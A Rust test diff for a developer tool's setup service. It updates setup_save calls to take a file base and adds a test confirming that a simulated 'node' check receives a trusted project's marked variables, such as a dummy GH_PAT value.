-        assert!(setup_save(&app, Setup { requirements: vec![Requirement::default()] }).is_err());
-        assert!(setup_save(&app, Setup { requirements: vec![Requirement { file: String::from("../x"), ..Default::default() }] }).is_err());
+        assert!(setup_save(&app, Setup { requirements: vec![Requirement::default()] }, &crate::services::whole_files::Base::unchecked()).is_err());
+        assert!(setup_save(&app, Setup { requirements: vec![Requirement { file: String::from("../x"), ..Default::default() }] }, &crate::services::whole_files::Base::unchecked()).is_err());
         let setup = Setup { requirements: vec![Requirement { tool: String::from("node"), min: String::from("22"), ..Default::default() }] };
-        setup_save(&app, setup.clone()).unwrap();
+        setup_save(&app, setup.clone(), &crate::services::whole_files::Base::unchecked()).unwrap();
         assert_eq!(setup_list(&app).unwrap(), setup);
         let saved = std::fs::read_to_string(root.join(SETUP_FILE)).unwrap();
         assert!(saved.contains("\"tool\": \"node\"") && !saved.contains("\"variable\""), "{saved}");
         let checked = setup_check(app).await.unwrap();
         assert_eq!(checked["requirements"][0]["state"], "missing", "the played computer has no node");
+    }
+
+    /// A tool's check in a trusted project gets the project's variables marked as environment variables.
+    #[tokio::test]
+    async fn a_tools_check_gets_the_projects_marked_variables() {
+        let dir = tempfile::tempdir().unwrap();
+        let (app, _) = crate::app::tests::test_app(&dir.path().join("data"));
+        let root = dir.path().join("repo");
+        crate::services::project_env::tests::trusted_project(&app, &root, &["GH_PAT|secret|"], &[("GH_PAT", json!("ghp_1"))]);
+        let played = crate::os::play(&app);
+        played.set_session_var("PATH", "/usr/bin").program("node", |mut call| {
+            call.print("v22.1.0\n");
+            0
+        });
+        setup_save(&app, Setup { requirements: vec![Requirement { tool: String::from("node"), min: String::from("22"), ..Default::default() }] }, &crate::services::whole_files::Base::unchecked()).unwrap();
+        let checked = setup_check(app).await.unwrap();
+        assert_eq!(checked["requirements"][0]["state"], "met");
+        assert_eq!(played.calls_of("node").pop().unwrap().var("GH_PAT"), Some("ghp_1"));
     }
 }
